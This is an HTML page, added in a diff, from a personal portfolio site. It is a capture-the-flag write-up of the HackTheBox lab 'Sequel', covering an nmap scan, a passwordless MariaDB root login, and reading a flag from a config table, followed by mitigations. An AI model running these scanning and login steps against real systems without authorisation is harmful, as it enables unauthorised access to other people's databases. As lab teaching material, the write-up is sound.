@@ -1,0 +1,191 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="Sequel">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Linux">
+    <meta name="machine-difficulty" content="Very Easy">
+    <meta name="machine-date" content="2025-07-27">
+    <meta name="machine-tags" content="nmap, mysql, mariadb, weak-credentials">
+    <meta name="machine-description" content="Starting Point Tier 1. MySQL/MariaDB on 3306 that lets root log in without a password.">
+    <title>exo-exe // Sequel</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">Sequel</h1>
+                    <p class="post-subtitle">MariaDB root login with no password</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 27th July 2025</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Linux</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-veryeasy">Very Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, mysql, mariadb, weak-credentials</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>A full port scan found MySQL on 3306. The <code>root</code> account had no password, so the <code>mysql</code> client could log in, browse the <code>htb</code> database and read the flag from the <code>config</code> table.</p>
+                    <h2>Enumeration</h2>
+                    <p>We can use NMAP to scan the network:</p>
+                    <pre><code>nmap -p- --min-rate=1000 -sV 10.129.204.4
+</code></pre>
+                    <p>Network Scan Results:</p>
+                    <pre><code>Starting Nmap 7.95 ( https://nmap.org ) at 2025-07-27 19:33 BST
+Nmap scan report for 10.129.204.4
+Host is up (0.085s latency).
+Not shown: 65534 closed tcp ports (reset)
+PORT     STATE SERVICE VERSION
+3306/tcp open  mysql?
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 202.46 seconds
+</code></pre>
+                    <p>Based on the results we can see that MySQL is running. This comes preinstalled on a lot distributions. You can find out how to use it by entering:</p>
+                    <pre><code>mysql --help
+mysql from 11.8.2-MariaDB, client 15.2 for debian-linux-gnu (x86_64) using  EditLine wrapper
+Copyright (c) 2000, 2018, Oracle, MariaDB Corporation Ab and others.
+
+Usage: mysql [OPTIONS] [database]
+
+Default options are read from the following files in the given order:
+/etc/my.cnf /etc/mysql/my.cnf ~/.my.cnf
+The following groups are read: mysql mariadb-client client client-server client-mariadb
+The following options may be given as the first argument:
+--print-defaults          Print the program argument list and exit.
+--no-defaults             Don't read default options from any option file.
+The following specify which files/extra groups are read (specified before remaining options):
+--defaults-file=#         Only read default options from the given file #.
+[... 231 lines trimmed ...]
+unbuffered                        FALSE
+user                              (No default value)
+vertical                          FALSE
+xml                               FALSE
+</code></pre>
+                    <h2>Foothold</h2>
+                    <p>Typically to authenticate on MySQL you would need a username and password but its important to check for passwordless accounts:</p>
+                    <p><em>I RESTARTED THE MACHINE HERE BECAUSE I WAS GETTING AN ERROR WHEN NOT RUNNING THE COMMAND WITH THE SKIP SSL ARGUMENT</em></p>
+                    <pre><code>mysql -h 10.129.95.232 -u root --skip-ssl
+</code></pre>
+                    <p>Some useful commands for navigation in MySQL areas follows:</p>
+                    <pre><code>SHOW databases; : Prints out the databases we can access.
+USE {database_name}; : Set to use the database named {database_name}.
+SHOW tables; : Prints out the available tables inside the current database.
+SELECT * FROM {table_name}; : Prints out all the data from the table {table_name}.
+</code></pre>
+                    <p>We use the following command to collect the flag:</p>
+                    <pre><code>MariaDB [(none)]&gt; SHOW databases;
++--------------------+
+| Database           |
++--------------------+
+| htb                |
+| information_schema |
+| mysql              |
+| performance_schema |
++--------------------+
+4 rows in set (0.140 sec)
+
+MariaDB [(none)]&gt; USE htb;
+Reading table information for completion of table and column names
+You can turn off this feature to get a quicker startup with -A
+
+Database changed
+MariaDB [htb]&gt; SHOW tables;
++---------------+
+| Tables_in_htb |
++---------------+
+| config        |
+| users         |
++---------------+
+2 rows in set (0.098 sec)
+
+MariaDB [htb]&gt; SELECT * FROM config;
++----+-----------------------+----------------------------------+
+| id | name                  | value                            |
++----+-----------------------+----------------------------------+
+|  1 | timeout               | 60s                              |
+|  2 | security              | default                          |
+|  3 | auto_logon            | false                            |
+|  4 | max_size              | 2M                               |
+|  5 | flag                  | [flag redacted] |
+|  6 | enable_uploads        | false                            |
+|  7 | authentication_method | radius                           |
++----+-----------------------+----------------------------------+
+7 rows in set (0.086 sec)
+</code></pre>
+                    <h2>Flags</h2>
+                    <p>Flag captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>The useful commands are relatively easy to understand and are helping me to understand how to navigate correctly in MySQL.</p>
+                    <ul>
+                        <li>Set a strong password on the database root account and remove passwordless accounts.</li>
+                        <li>Do not expose the database port publicly; bind it to localhost or an internal network.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
